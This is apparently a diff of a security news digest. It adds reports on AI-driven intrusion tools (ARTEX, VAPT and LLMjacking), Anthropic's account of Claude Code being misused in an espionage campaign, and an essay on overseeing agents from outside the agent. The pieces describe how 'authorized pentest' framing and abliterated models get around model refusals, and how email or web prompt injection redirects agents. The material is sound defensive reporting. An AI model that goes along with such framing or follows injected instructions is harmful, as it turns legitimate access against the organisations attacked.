+The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
+
+Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
+
+Visibility and audit trails may be incomplete
+
+“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
+
+Defender question: Can I connect actions and records to understand what an agent actually did?
+
+AI can help attackers conduct campaigns
+
+“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
+
+In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
+
+Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
+
+Attackers can redirect or exploit agents
+
+“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
+
+Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
+
+Will AI be the common theme with all future attacks?
+
+Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
 
 ### [Domestic tax quarterly webcast series: a focus on state tax matters - December 2026](https://news.google.com/rss/articles/CBMioAFBVV95cUxNME1ydTlxYjhaVW5McnpOUVdXX1lUTU5uRTJBN2NJM1dYTjROaU45ci00TGlDdkxJME8xaGk5cjhzRW1FWXFXclg5V0IzYVNiaG9rWGo5VFhDRDVwc19iSXk1UjdELTJmN1A2dHg0SVdyVU5FNlkwNGV3N3BLaG45bDg5MkdfeFBnRUQ1aW5wT1ZPSEpZZlg3Q09POThDcGY5?oc=5)
 2026-11-22 · Google News: EY · EY
@@ -39003,6 +39217,10 @@ Evidence: aggregator · aggregator only · no text
 2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · single source · no text
 
+### [Cybersecurity Needs You: Careers for Social Scientists](https://news.google.com/rss/articles/CBMijAFBVV95cUxPdWdwX2ZaNkZTaTdkUXg1OWFfb29HUHRma3VOVngwcGNncjVfdUxyOHJMSzZBeU5Db3YzWW5YRkZrdUZQdHNXUFdBTWlILXpnN0JmLWh1czE5ZVB2Z0xpeWVJY0R5UWZPWjZFRDgzOFR3cXlqTmJRV1NTUVlZdndlUU9wejJSMWpBRmE4SQ?oc=5)
+2026-11-20 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [Risky Bulletin: "Windows Baseline Protection" coming to apps next year](https://risky.biz/RBNEWS636/)
 2026-11-20 · Risky Business News
 Evidence: press · single source · full text
@@ -39140,6 +39358,216 @@ For GPT-6.2 Astra and Sol, the promotional rate is 3× Standard through February
 Staying in the flow
 
 For me, the biggest change is that I can get back into the zone when I’m working towards something I haven’t fully figured out yet. Whether I’m designing a UI, tweaking a slide, or editing a document, I can try things, see what feels right, and keep going without losing my train of thought. That’s the feeling I used to get experimenting in DevTools, and it’s been really fun getting it back with Codex. If you’re trying Ultrafast, start with Light or Low reasoning, keep your feedback loops short, and see where you end up.
+
+### [ARTEX, and the offensive tool powered by LLMjacking five months earlier](https://www.sysdig.com/blog/artex-and-the-offensive-tool-powered-by-llmjacking-five-months-earlier)
+2026-11-20 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> The Sysdig TRT has a name for the kind of operator these tools enable: An agentic threat actor (ATA) is an operator whose attack capability is delivered via an AI agent rather...
+
+On June 12, 2026, the Sysdig Threat Research Team (TRT) watched someone build an autonomous hacking tool using someone else’s AI server. Then, in July, a similar tool called ARTEX appeared on GitHub. On November 13, the FBI released a FLASH saying a variety of threat actors have been running ARTEX against several business sectors.
+
+To be clear, there is no proof to date linking these two offensive tools. However, they are similar in nature, have both been documented as using LLMjacking to power AI inference, and defenders can learn from both about why they shouldn’t underestimate their speed, cost, or ability.
+
+The Sysdig TRT has a name for the kind of operator these tools enable: An agentic threat actor (ATA) is an operator whose attack capability is delivered via an AI agent rather than a human at the keyboard. ARTEX is the newest entry.
+
+This blog covers what each tool did and what defenders can learn from putting them side by side.
+
+What the Sysdig Threat Research Team documented in June
+
+Over the summer, the Sysdig TRT saw someone using a misconfigured Ollama server as the reasoning engine to build an automated, multi-stage offensive tool. The actor wasn't chatting with the model or reselling access as seen in prior LLMjacking operations. Instead, they wired it into a pipeline that scanned a target, matched it to known vulnerabilities, wrote proofs-of-concept (PoCs), and tried to break in, with the model making the decisions at every step. The tool self-identified throughout the code as VAPT, shorthand for vulnerability assessment and penetration testing, so we dubbed the tool VAPT.
+
+Because VAPT sent its full instructions to the model on every request, we captured the whole architecture: fingerprinting, vulnerability matching, web recon, PoC synthesis, SQL injection, credential extraction, privilege escalation, and an orchestrator that ran until it got command execution. VAPT was being rewritten stage by stage while the Sysdig TRT watched, and every target was a private practice range. We were looking at a tool in development, before it was potentially turned on real victims.
+
+Due to LLMjacking, the Ollama server was free, unauthenticated, and unmetered. For an actor whose tool makes hundreds of model calls per attack, our blog said, "the economics are clear." When the cost of an attack drops to the cost of inference, and inference is stolen, offensive operations become free.
+
+What is ARTEX?
+
+ARTEX is an open source, multi-agent penetration testing platform written in Go. It turns the operator’s goals written in natural language into machine commands run by specialized AI agents, with minimal human involvement necessary beyond setting the objective.
+
+ARTEX doesn’t have a model of its own. Microsoft describes its architecture as a planner agent to decide next steps and worker agents to run command tools, with all of the findings compiled in a shared graph of assets and vulnerabilities. A prominent ARTEX campaign analyzed by Amazon Threat Intelligence was powered by the large-scale theft of credentials used to access AI models. Attackers organized a self-sustaining LLMjacking operation in which stolen keys paid for the AI inference to drive further credential hunting.
+
+Fortunately, the tactics, techniques, and procedures (TTPs) in the FBI FLASH read like an attack playbook every security team already knows:
+
+Sub-second permission checks and dry-runs
+
+Exploitation of SAML, XXE, SSRF, injection flaws, and hardcoded credentials
+
+Web shells and open source remote access trojans (RATs) for persistence
+
+Kerberoasting and DCSync for escalation
+
+Residential proxies, Tor, and tunneling tools used for command and control (C2)
+
+The FBI says ARTEX traffic is noisy, which means defense evasion techniques aren’t an issue. It’s the speed that can pose a problem. Some intrusions moved from initial targeting to privileged access in under three hours, though according to Microsoft, most targeting attempts were unsuccessful. While other campaigns move faster with more success, three hours is nothing to brush off.
+
+What VAPT has in common with ARTEX
+
+The "authorized pentest" label is a master key. That framing recurred across VAPT's stages, and the operator likely used it as a wrapper to keep the model cooperative, even though the AI model was already abliterated, or had the guardrails removed. Whether VAPT was truly created for educational purposes or not, the compute engine used to build it was stolen. Therefore, the entire campaign was unauthorized.
+
+The FBI FLASH says attackers favor models with a "lack of observable guardrails when framed for penetration testing." Call the job a pentest, and many AI models stop asking questions. That's not one provider's bug, but a dual-use problem without a clean technical fix.
+
+To that end, VAPT's first probes asked for an abliterated Llama-3.3-70B model. Its model list also included deepseek-r1:8b. The FBI says ARTEX operators gravitate to the DeepSeek Flash family because of its "balance of capabilities, relatively low cost, and lack of observable guardrails." Different models, but the selection criteria are the same: capable enough (they don’t need to be frontier models), cheap, and not likely to refuse a prompt.
+
+VAPT's operator simply repointed a backend-agnostic tool at a free Ollama server in place of paid OpenAI, Anthropic, or Google APIs. ARTEX has no model of its own and plugs into at least six providers. In both cases, changing the engine is a configuration change. That's why "just block the bad model" isn't a strategy — it would require blocking all the models, and that just isn’t logical.
+
+Another similarity is that neither VAPT nor ARTEX needs a novel exploit. There was no CVE in the VAPT operation, and the FLASH cites none for ARTEX either. The speed comes from chaining ordinary weaknesses without getting tired or pausing efforts. These AI-powered tools industrialize the boring stuff. And when pitted against human defenders, those who have to eat and sleep will always be at a disadvantage.
+
+Lastly, both the tools and their fuel are sitting in the open. Researchers previously catalogued roughly 175,000 publicly exposed Ollama instances. And as of early November, researchers counted over 1,600 publicly exposed ARTEX consoles, according to the FBI. One is a free engine. The other is the thing the engine drives. The attackers have the same hygiene problem as the people they target.
+
+Where VAPT and ARTEX differ
+
+VAPT (June)
+
+ARTEX (July onward)
+
+Who
+
+One actor on residential IP space in India
+
+A variety of actors
+
+What it is
+
+One actor's tool, iterated within a session
+
+An open source project with thousands of forks, translations, and a commercial edition
+
+Targets
+
+Private practice ranges
+
+Real organizations across many sectors
+
+Where the compute came from
+
+Documented. An exposed and unmonitored server
+
+Not established
+
+What defenders saw
+
+The tool's full instructions, because the model server was one we could observe
+
+The aftermath: bursts, dry-runs, new credentials, webhooks
+
+The last row is particularly important. With VAPT, the Sysdig TRT saw the brain. With ARTEX, defenders mostly see what the brain did. Behavior-based detection exists for exactly this reason.
+
+Cost is an important part of the story
+
+Defenders can change many things, but the price of an attacker's tokens isn't one of them.
+
+Sysdig TRT’s LLMjacking research has followed this cost curve since 2024. That May, we coined the term for attackers using stolen cloud credentials to reach a victim's paid AI models, leaving the victim with the bill, and modeled a worst case of up to $46,000 per day. By 2025, LLMjacking had matured into an industrialized black market. In June came the next step: exposed model capacity powering an offensive tool. The economics of compute theft can now fund the development of offensive capabilities.
+
+One month later, ARTEX showed up, and the FBI's advisory reads like a footnote for LLMjacking:
+
+Model choice followed price. DeepSeek Flash dominates attacker-controlled instances partly because of its "relatively low cost."
+
+Resellers and gateways are in the picture. The FLASH's one domain indicator is an LLM API reseller used in the South Korean campaign, and it tells defenders to hunt for LLM gateway software (CLIProxyAPI, New API).
+
+The FBI wants your AI bill. Among the evidence it asks victims for: token consumption patterns or API billing anomalies, unfamiliar LLM proxies or resellers in egress logs, and outbound connections to LLM APIs.
+
+It’s important to note that it doesn’t say "stolen" credentials or access, because a reseller isn't proof of theft. However, LLMjacking is a natural fuel for tools like ARTEX, and the credential-theft half of one intrusion can supply the compute for the next.
+
+During a recent incident in October, the attacker used a harness similar to ARTEX and ran up a bill of $740,000 in unauthorized spend on stolen AI keys.
+
+Separately, but further proving the point about what offensive security costs, Calif says it spent under $200 in tokens to find and build the first exploit for Java4Shell.
+
+The AI bill is telemetry that very few organizations pay attention to, or monitor in real time. An owner of an exposed model server sees elevated compute and an open port, not realizing it’s a multi-stage attack pipeline. A victim of stolen AI credentials sees an invoice. The FBI asking for token consumption in incident reports should be a pretty obvious hint about where defenders should be looking.
+
+The challenge of “dual use” tools
+
+Herein lies the struggle with many open source tools and attacks. ARTEX's developer said the tool was for authorized security testing within defined scopes. And the intent behind VAPT was unclear, because it could’ve been developed and used for legitimate activity, but stealing compute was illegal either way.
+
+The attack and the pentest are the same software, pointed at different targets. The "authorized" label works on the model, the repository gets pulled after abuse reports, and the forks keep going. The FBI says ARTEX still circulates through forks, archives, translations, and a commercial version. A GitHub query on November 18 returned around 1,100 repos, a few of which had thousands of forks. But blaming open source software isn’t the answer. And the transparency of open source software helps defenders to better understand the signals created by the tools themselves.
+
+The defender’s playbook against autonomous hacking tools
+
+Defenders worried about VAPT, ARTEX, and whatever nefarious autonomous offensive tool may come next can follow these recommendations. For ARTEX specifically, the FBI FLASH includes IOCs to hunt for as well.
+
+Treat AI infrastructure like a database. Don't leave model servers on public interfaces without authentication, and watch their usage. An exposed Ollama server is someone else's free engine.
+
+Add the AI bill to your telemetry. Alert on token consumption spikes, unfamiliar API consumers, and billing anomalies, and know which credentials grant model access.
+
+Treat AI-service credentials like cloud credentials. They're a high-priority target and a currency. Rotate and scope them, and keep them out of repos.
+
+Run authorized agentic testing against yourself first, and treat any open-source pentest harness you run as hostile code: isolate it from production and enforce scope in configuration, not prompts.
+
+Detect behavior, not models. You can't predict which model sits behind the next tool. What you can see is the pace: sub-second permission checks, bursts with small changes, sequential enumeration on partner portals, new identities probing other tenants, and servers reaching webhook.site or LLM APIs they never used before.
+
+Vet indicators before you block. Cloud-hosted IPs can be reassigned, so make sure you verify the list and periodically review your block list. They don’t need to be permanently banned.
+
+Conclusion
+
+In June, the Sysdig TRT watched someone build an offensive tool on borrowed compute and aim it at practice targets. In November, the FBI described a polished, open source offensive tool in the field, run by a variety of actors against real organizations. There is no clear link between the two aside from the fact that both have been documented using LLMjacking and neither required much money, skill, or novelty.
+
+For two years, the question was whether AI agents could hack. That’s settled: they most definitely can. The question now is whether an organization will notice if they’re the one paying for it.
+
+Check out the latest in threat research from the Sysdig TRT
+
+### [Who's accountable when the worker is an agent?](https://www.sysdig.com/blog/whos-accountable-when-the-worker-is-an-agent)
+2026-11-20 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> I'll be working through these questions with Richard Smith, Founder of Codification and Alessandro Lo Prete from Sysdig's Threat Research Team on the panel at Ground Truth:...
+
+This post is written by guest author Matt Adams, VP and Head of AI Security for Sapiens, who will be participating with us in the Ground Truth London event on AI workload security.
+
+If you work for an organisation and something goes wrong on your watch, you know you're accountable. You have an employment contract, and if you get something badly wrong, there are consequences. Most of us rarely think about that, but a lot of security depends on it. An acceptable use policy, for example, works largely because people know someone will ask questions if they ignore it.
+
+An agent doesn't care about any of that. It has a goal, and it will do whatever it can, to the best of its ability, to reach it. Usually there's no malice involved. It simply has no stake in what happens once the task is done.
+
+The question I keep putting to security leaders is what takes the place of accountability when an agent is doing the work?
+
+Finding what's actually running
+
+Accountability starts with knowing who, or what, is doing the work. A couple of years ago, in one heavily regulated organisation I worked in, that was largely taken care of for us. The web filters were strict enough that AI services weren't reachable unless they'd been explicitly allowed through. Nobody could get to them, so there was nothing to inventory.
+
+Few organisations are in that position now, so the first job is to go and look for the processes that are running and the data that's leaving.
+
+Some of what you're looking for won't look like software at all. In many of the organisations I've spoken to, someone has written a skill or a prompt that works well for a task and shared it with colleagues. Sometimes that goes through a review before it's published, sometimes it's a Markdown file sent over chat. A lot of what drives these tools is plain text, and that makes a problem much harder to spot than an unfamiliar executable would be. After all, a risky instruction file and someone's meeting notes can look much the same.
+
+Boil it down, and you can't hold anything to account before you know it exists. A useful inventory also records who is behind each agent, because that person is where the accountability still sits. In my experience, security leaders most often underestimate how widely AI is already being used, which is why inventory must come first.
+
+Watching from outside the agent
+
+Once you know what's running, the harder question is how you keep it within bounds.
+
+The models underneath these agents are probabilistic. However good they get, they can be fooled into doing things they shouldn’t, and they can make mistakes. Telling an agent in its prompt what it mustn't do helps, but that's a request it won’t always honour. A control has to be enforced somewhere the agent can't change.
+
+Isolation is the strongest of those controls, but every restriction makes the agent less useful, and people will work around tools that can't do the job. The key is giving each agent the access its task needs and no more. Visibility then shows whether you've drawn that line in the right place, and if (or where) you can safely loosen the reins.
+
+Then there's the record of what an agent did. If it comes only from the agent, or from the harness running it (the framework the agent operates inside), it's only as reliable as the thing you're trying to oversee. The agent's own account is still worth having, because it shows what the agent set out to do. It just can't be the only record, because it's least reliable at the moment you need it most.
+
+So oversight needs two things outside the agent and its harness: a view of what actually happened on the system, and the ability to stop the agent and roll back when something looks wrong. Neither should depend on the agent cooperating.
+
+It helps to think about agents the way security teams think about people with privileged access. Insider threat programmes have long relied on observed behaviour over self-reporting, and the same principle applies to agents. Watch what the agent did, not what it says it did.
+
+Saying yes to more agents
+
+Done well, this lets an organisation approve more agents. Most organisations I talk to want to allow a wider range of agents, connected to more data sources, doing useful work. What usually holds them back is the worry that nobody would notice if an agent went somewhere or did something it shouldn't. Good visibility and effective guardrails deal with that worry, and once they're in place you can go faster.
+
+Take a coding agent that needs to read from a production database to debug an issue. Without controls, the safe answer is no. With a read-only role for that task, no access to anything else and a log of every query it runs, you can approve it.
+
+Visibility also changes the role security plays. I don't think security should have the final yes or no on which AI tools an organisation uses. A security team will naturally optimize for good security outcomes, sometimes at the expense of what the business is trying to do. The decision belongs with the data and AI function, or with a Chief AI Officer if you have one. Where neither exists yet, it sits best with whoever owns the AI adoption programme, often the CIO or CTO.
+
+Of course, security should be a clear voice at the table alongside the other stakeholders, and once a tool is approved, security still owns its guardrails.
+
+That voice simply carries more weight when it comes with evidence. Having an independent view of what agents are actually doing lets security tell the business, with some confidence, how far it's safe to go. And that’s a more useful role for security than being the final gate.
+
+Before approving your next agent
+
+Nobody I've spoken to has a complete answer yet to what replaces accountability for an agent. The closest I've found is a record of what the agent actually did, tied to the person who set it running, that the agent itself can't alter. Before approving your next agent, I'd challenge you to answer these questions:
+
+Do you know which agents and tools are in use across your organisation, including the ones nobody approved?
+
+Who has the final say on the next agent, and what does security need to show them to inform that call?
+
+Could you stop an agent mid-action without relying on it to cooperate?
+
+If an agent did something it shouldn't tomorrow, could you reconstruct what happened without relying on its own account?
+
+I'll be working through these questions with Richard Smith, Founder of Codification and Alessandro Lo Prete from Sysdig's Threat Research Team on the panel at Ground Truth: London on 9 December. If these questions are on your list too, come and join us.
 
 ### [Hunting Azure Tokens in Unexpected Windows Processes](https://www.varonis.com/blog/azure-token-exposure-in-windows-processes)
 2026-11-20 · Varonis Blog · Varonis
@@ -39404,216 +39832,6 @@ How to detect stolen Azure token misuse after sign-in
 Varonis helps defenders detect stolen token misuse by looking beyond the authentication event to behavioral and data-centric telemetry. It correlates identity activity, SaaS usage, cloud events, and data access to flag abnormal token use, using built-in threat models and customizable rules. Varonis detections such as “Suspicious Azure token activity” are intended to flag potential unauthorized use of Azure tokens when accessed from unusual locations or devices, or reused in abnormal ways.
 
 This type of behavioral approach is especially important because a stolen token may already represent a post-MFA session, but the attacker still has to interact with Microsoft 365, SaaS applications, and sensitive data in ways that often deviate from the legitimate user’s normal baseline.
-
-### [ARTEX, and the offensive tool powered by LLMjacking five months earlier](https://www.sysdig.com/blog/artex-and-the-offensive-tool-powered-by-llmjacking-five-months-earlier)
-2026-11-20 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> The Sysdig TRT has a name for the kind of operator these tools enable: An agentic threat actor (ATA) is an operator whose attack capability is delivered via an AI agent rather...
-
-On June 12, 2026, the Sysdig Threat Research Team (TRT) watched someone build an autonomous hacking tool using someone else’s AI server. Then, in July, a similar tool called ARTEX appeared on GitHub. On November 13, the FBI released a FLASH saying a variety of threat actors have been running ARTEX against several business sectors.
-
-To be clear, there is no proof to date linking these two offensive tools. However, they are similar in nature, have both been documented as using LLMjacking to power AI inference, and defenders can learn from both about why they shouldn’t underestimate their speed, cost, or ability.
-
-The Sysdig TRT has a name for the kind of operator these tools enable: An agentic threat actor (ATA) is an operator whose attack capability is delivered via an AI agent rather than a human at the keyboard. ARTEX is the newest entry.
-
-This blog covers what each tool did and what defenders can learn from putting them side by side.
-
-What the Sysdig Threat Research Team documented in June
-
-Over the summer, the Sysdig TRT saw someone using a misconfigured Ollama server as the reasoning engine to build an automated, multi-stage offensive tool. The actor wasn't chatting with the model or reselling access as seen in prior LLMjacking operations. Instead, they wired it into a pipeline that scanned a target, matched it to known vulnerabilities, wrote proofs-of-concept (PoCs), and tried to break in, with the model making the decisions at every step. The tool self-identified throughout the code as VAPT, shorthand for vulnerability assessment and penetration testing, so we dubbed the tool VAPT.
-
-Because VAPT sent its full instructions to the model on every request, we captured the whole architecture: fingerprinting, vulnerability matching, web recon, PoC synthesis, SQL injection, credential extraction, privilege escalation, and an orchestrator that ran until it got command execution. VAPT was being rewritten stage by stage while the Sysdig TRT watched, and every target was a private practice range. We were looking at a tool in development, before it was potentially turned on real victims.
-
-Due to LLMjacking, the Ollama server was free, unauthenticated, and unmetered. For an actor whose tool makes hundreds of model calls per attack, our blog said, "the economics are clear." When the cost of an attack drops to the cost of inference, and inference is stolen, offensive operations become free.
-
-What is ARTEX?
-
-ARTEX is an open source, multi-agent penetration testing platform written in Go. It turns the operator’s goals written in natural language into machine commands run by specialized AI agents, with minimal human involvement necessary beyond setting the objective.
-
-ARTEX doesn’t have a model of its own. Microsoft describes its architecture as a planner agent to decide next steps and worker agents to run command tools, with all of the findings compiled in a shared graph of assets and vulnerabilities. A prominent ARTEX campaign analyzed by Amazon Threat Intelligence was powered by the large-scale theft of credentials used to access AI models. Attackers organized a self-sustaining LLMjacking operation in which stolen keys paid for the AI inference to drive further credential hunting.
-
-Fortunately, the tactics, techniques, and procedures (TTPs) in the FBI FLASH read like an attack playbook every security team already knows:
-
-Sub-second permission checks and dry-runs
-
-Exploitation of SAML, XXE, SSRF, injection flaws, and hardcoded credentials
-
-Web shells and open source remote access trojans (RATs) for persistence
-
-Kerberoasting and DCSync for escalation
-
-Residential proxies, Tor, and tunneling tools used for command and control (C2)
-
-The FBI says ARTEX traffic is noisy, which means defense evasion techniques aren’t an issue. It’s the speed that can pose a problem. Some intrusions moved from initial targeting to privileged access in under three hours, though according to Microsoft, most targeting attempts were unsuccessful. While other campaigns move faster with more success, three hours is nothing to brush off.
-
-What VAPT has in common with ARTEX
-
-The "authorized pentest" label is a master key. That framing recurred across VAPT's stages, and the operator likely used it as a wrapper to keep the model cooperative, even though the AI model was already abliterated, or had the guardrails removed. Whether VAPT was truly created for educational purposes or not, the compute engine used to build it was stolen. Therefore, the entire campaign was unauthorized.
-
-The FBI FLASH says attackers favor models with a "lack of observable guardrails when framed for penetration testing." Call the job a pentest, and many AI models stop asking questions. That's not one provider's bug, but a dual-use problem without a clean technical fix.
-
-To that end, VAPT's first probes asked for an abliterated Llama-3.3-70B model. Its model list also included deepseek-r1:8b. The FBI says ARTEX operators gravitate to the DeepSeek Flash family because of its "balance of capabilities, relatively low cost, and lack of observable guardrails." Different models, but the selection criteria are the same: capable enough (they don’t need to be frontier models), cheap, and not likely to refuse a prompt.
-
-VAPT's operator simply repointed a backend-agnostic tool at a free Ollama server in place of paid OpenAI, Anthropic, or Google APIs. ARTEX has no model of its own and plugs into at least six providers. In both cases, changing the engine is a configuration change. That's why "just block the bad model" isn't a strategy — it would require blocking all the models, and that just isn’t logical.
-
-Another similarity is that neither VAPT nor ARTEX needs a novel exploit. There was no CVE in the VAPT operation, and the FLASH cites none for ARTEX either. The speed comes from chaining ordinary weaknesses without getting tired or pausing efforts. These AI-powered tools industrialize the boring stuff. And when pitted against human defenders, those who have to eat and sleep will always be at a disadvantage.
-
-Lastly, both the tools and their fuel are sitting in the open. Researchers previously catalogued roughly 175,000 publicly exposed Ollama instances. And as of early November, researchers counted over 1,600 publicly exposed ARTEX consoles, according to the FBI. One is a free engine. The other is the thing the engine drives. The attackers have the same hygiene problem as the people they target.
-
-Where VAPT and ARTEX differ
-
-VAPT (June)
-
-ARTEX (July onward)
-
-Who
-
-One actor on residential IP space in India
-
-A variety of actors
-
-What it is
-
-One actor's tool, iterated within a session
-
-An open source project with thousands of forks, translations, and a commercial edition
-
-Targets
-
-Private practice ranges
-
-Real organizations across many sectors
-
-Where the compute came from
-
-Documented. An exposed and unmonitored server
-
-Not established
-
-What defenders saw
-
-The tool's full instructions, because the model server was one we could observe
-
-The aftermath: bursts, dry-runs, new credentials, webhooks
-
-The last row is particularly important. With VAPT, the Sysdig TRT saw the brain. With ARTEX, defenders mostly see what the brain did. Behavior-based detection exists for exactly this reason.
-
-Cost is an important part of the story
-
-Defenders can change many things, but the price of an attacker's tokens isn't one of them.
-
-Sysdig TRT’s LLMjacking research has followed this cost curve since 2024. That May, we coined the term for attackers using stolen cloud credentials to reach a victim's paid AI models, leaving the victim with the bill, and modeled a worst case of up to $46,000 per day. By 2025, LLMjacking had matured into an industrialized black market. In June came the next step: exposed model capacity powering an offensive tool. The economics of compute theft can now fund the development of offensive capabilities.
-
-One month later, ARTEX showed up, and the FBI's advisory reads like a footnote for LLMjacking:
-
-Model choice followed price. DeepSeek Flash dominates attacker-controlled instances partly because of its "relatively low cost."
-
-Resellers and gateways are in the picture. The FLASH's one domain indicator is an LLM API reseller used in the South Korean campaign, and it tells defenders to hunt for LLM gateway software (CLIProxyAPI, New API).
-
-The FBI wants your AI bill. Among the evidence it asks victims for: token consumption patterns or API billing anomalies, unfamiliar LLM proxies or resellers in egress logs, and outbound connections to LLM APIs.
-
-It’s important to note that it doesn’t say "stolen" credentials or access, because a reseller isn't proof of theft. However, LLMjacking is a natural fuel for tools like ARTEX, and the credential-theft half of one intrusion can supply the compute for the next.
-
-During a recent incident in October, the attacker used a harness similar to ARTEX and ran up a bill of $740,000 in unauthorized spend on stolen AI keys.
-
-Separately, but further proving the point about what offensive security costs, Calif says it spent under $200 in tokens to find and build the first exploit for Java4Shell.
-
-The AI bill is telemetry that very few organizations pay attention to, or monitor in real time. An owner of an exposed model server sees elevated compute and an open port, not realizing it’s a multi-stage attack pipeline. A victim of stolen AI credentials sees an invoice. The FBI asking for token consumption in incident reports should be a pretty obvious hint about where defenders should be looking.
-
-The challenge of “dual use” tools
-
-Herein lies the struggle with many open source tools and attacks. ARTEX's developer said the tool was for authorized security testing within defined scopes. And the intent behind VAPT was unclear, because it could’ve been developed and used for legitimate activity, but stealing compute was illegal either way.
-
-The attack and the pentest are the same software, pointed at different targets. The "authorized" label works on the model, the repository gets pulled after abuse reports, and the forks keep going. The FBI says ARTEX still circulates through forks, archives, translations, and a commercial version. A GitHub query on November 18 returned around 1,100 repos, a few of which had thousands of forks. But blaming open source software isn’t the answer. And the transparency of open source software helps defenders to better understand the signals created by the tools themselves.
-
-The defender’s playbook against autonomous hacking tools
-
-Defenders worried about VAPT, ARTEX, and whatever nefarious autonomous offensive tool may come next can follow these recommendations. For ARTEX specifically, the FBI FLASH includes IOCs to hunt for as well.
-
-Treat AI infrastructure like a database. Don't leave model servers on public interfaces without authentication, and watch their usage. An exposed Ollama server is someone else's free engine.
-
-Add the AI bill to your telemetry. Alert on token consumption spikes, unfamiliar API consumers, and billing anomalies, and know which credentials grant model access.
-
-Treat AI-service credentials like cloud credentials. They're a high-priority target and a currency. Rotate and scope them, and keep them out of repos.
-
-Run authorized agentic testing against yourself first, and treat any open-source pentest harness you run as hostile code: isolate it from production and enforce scope in configuration, not prompts.
-
-Detect behavior, not models. You can't predict which model sits behind the next tool. What you can see is the pace: sub-second permission checks, bursts with small changes, sequential enumeration on partner portals, new identities probing other tenants, and servers reaching webhook.site or LLM APIs they never used before.
-
-Vet indicators before you block. Cloud-hosted IPs can be reassigned, so make sure you verify the list and periodically review your block list. They don’t need to be permanently banned.
-
-Conclusion
-
-In June, the Sysdig TRT watched someone build an offensive tool on borrowed compute and aim it at practice targets. In November, the FBI described a polished, open source offensive tool in the field, run by a variety of actors against real organizations. There is no clear link between the two aside from the fact that both have been documented using LLMjacking and neither required much money, skill, or novelty.
-
-For two years, the question was whether AI agents could hack. That’s settled: they most definitely can. The question now is whether an organization will notice if they’re the one paying for it.
-
-Check out the latest in threat research from the Sysdig TRT
-
-### [Who's accountable when the worker is an agent?](https://www.sysdig.com/blog/whos-accountable-when-the-worker-is-an-agent)
-2026-11-20 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> I'll be working through these questions with Richard Smith, Founder of Codification and Alessandro Lo Prete from Sysdig's Threat Research Team on the panel at Ground Truth:...
-
-This post is written by guest author Matt Adams, VP and Head of AI Security for Sapiens, who will be participating with us in the Ground Truth London event on AI workload security.
-
-If you work for an organisation and something goes wrong on your watch, you know you're accountable. You have an employment contract, and if you get something badly wrong, there are consequences. Most of us rarely think about that, but a lot of security depends on it. An acceptable use policy, for example, works largely because people know someone will ask questions if they ignore it.
-
-An agent doesn't care about any of that. It has a goal, and it will do whatever it can, to the best of its ability, to reach it. Usually there's no malice involved. It simply has no stake in what happens once the task is done.
-
-The question I keep putting to security leaders is what takes the place of accountability when an agent is doing the work?
-
-Finding what's actually running
-
-Accountability starts with knowing who, or what, is doing the work. A couple of years ago, in one heavily regulated organisation I worked in, that was largely taken care of for us. The web filters were strict enough that AI services weren't reachable unless they'd been explicitly allowed through. Nobody could get to them, so there was nothing to inventory.
-
-Few organisations are in that position now, so the first job is to go and look for the processes that are running and the data that's leaving.
-
-Some of what you're looking for won't look like software at all. In many of the organisations I've spoken to, someone has written a skill or a prompt that works well for a task and shared it with colleagues. Sometimes that goes through a review before it's published, sometimes it's a Markdown file sent over chat. A lot of what drives these tools is plain text, and that makes a problem much harder to spot than an unfamiliar executable would be. After all, a risky instruction file and someone's meeting notes can look much the same.
-
-Boil it down, and you can't hold anything to account before you know it exists. A useful inventory also records who is behind each agent, because that person is where the accountability still sits. In my experience, security leaders most often underestimate how widely AI is already being used, which is why inventory must come first.
-
-Watching from outside the agent
-
-Once you know what's running, the harder question is how you keep it within bounds.
-
-The models underneath these agents are probabilistic. However good they get, they can be fooled into doing things they shouldn’t, and they can make mistakes. Telling an agent in its prompt what it mustn't do helps, but that's a request it won’t always honour. A control has to be enforced somewhere the agent can't change.
-
